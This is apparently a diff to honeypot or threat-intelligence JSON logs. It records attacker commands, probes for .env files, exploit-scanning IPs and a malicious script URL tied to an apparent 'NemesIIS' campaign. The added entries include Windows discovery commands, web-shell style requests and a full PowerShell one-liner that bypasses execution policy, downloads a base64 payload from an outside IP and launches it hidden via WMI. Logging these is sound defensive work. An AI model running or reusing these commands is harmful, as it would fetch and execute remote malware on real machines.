@@ -966,6 +966,24 @@
       "answered_by": "canned"
     },
     {
+      "command": "GET /b244201443.ashx?k=k7Xq2mZ9rT4w\u0026a=info",
+      "category": "other",
+      "times_seen": 33,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-14",
+      "last_seen": "2026-12-14",
+      "answered_by": "agent"
+    },
+    {
+      "command": "GET /b244201443.aspx?k=k7Xq2mZ9rT4w\u0026a=info",
+      "category": "other",
+      "times_seen": 32,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-14",
+      "last_seen": "2026-12-14",
+      "answered_by": "agent"
+    },
+    {
       "command": "(wmic logicaldisk get name) \u003e %TEMP%\\kh_o\u003cid\u003e 2\u003e %TEMP%\\kh_e\u003cid\u003e \u0026 echo KH-END\u003e\u003e%TEMP%\\kh_o\u003cid\u003e",
       "category": "discovery",
       "times_seen": 11,
@@ -1275,6 +1293,15 @@
       "command": "(type C:\\ProgramData\\w\\pc_stage.log 2\u003enul \u0026 echo E0F) \u003e %TEMP%\\o 2\u003e %TEMP%\\e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
       "category": "other",
       "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-14",
+      "last_seen": "2026-12-14",
+      "answered_by": "canned"
+    },
+    {
+      "command": "\"powershell -NoP -W H -ExecutionPolicy Bypass -c \"$d='C:\\ProgramData\\WinMs';$null=New-Item -ItemType Directory -Force $d;if(-not(Test-Path $d)){$d=$env:TEMP+'\\W'};$p=$d+'\\h.ps1';$b=(New-Object Net.WebClient).DownloadString('http://108.181.168.179:80/a714b060f.aspx');$t=[Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($b));$t=$t.Replace('__RIG__','h<honeypot>_443');[IO.File]::WriteAllText($p,$t);([wmiclass]'Win32_Process').Create('powershell -NoP -W H -ExecutionPolicy Bypass -File '+$p)\"\"",
+      "category": "download",
+      "times_seen": 1,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14",
@@ -2388,8 +2415,8 @@
     {
       "path": ".env",
       "kind": "environment and app settings",
-      "times_requested": 32,
-      "distinct_sources": 19,
+      "times_requested": 33,
+      "distinct_sources": 20,
       "first_seen": "2026-12-12",
       "last_seen": "2026-12-14"
     },
@@ -3867,6 +3894,14 @@
     },
     {
       "path": ".elasticbeanstalk/config.yml",
+      "kind": "environment and app settings",
+      "times_requested": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-14",
+      "last_seen": "2026-12-14"
+    },
+    {
+      "path": ".env-246df299dd1c",
       "kind": "environment and app settings",
       "times_requested": 1,
       "distinct_sources": 1,
@@ -6525,6 +6560,17 @@
   "generated": "2026-12-14",
   "ips": [
     {
+      "ip": "1.15.228.206",
+      "first_seen": "2026-12-14",
+      "last_seen": "2026-12-14",
+      "requests": 4,
+      "kind": "exploit",
+      "user_agents": [
+        "nemesiis-cve-2026-142748-poc"
+      ],
+      "source": "observed"
+    },
+    {
       "ip": "103.20.212.141",
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14",
@@ -6603,7 +6649,7 @@
       "ip": "146.70.117.111",
       "first_seen": "2026-12-13",
       "last_seen": "2026-12-14",
-      "requests": 436,
+      "requests": 587,
       "kind": "exploit",
       "user_agents": [
         "nemesiis-cve-2026-142748-poc"
@@ -7264,7 +7310,6 @@
       "type": "script",
       "size": 50096,
       "url": "http://108.181.168.179:80/a714b060f.aspx",
-      "virustotal": "0/59",
       "sandbox_report": "https://tria.ge/261213-tf61zsex31",
       "delivered_by": "NemesIIS"
     },
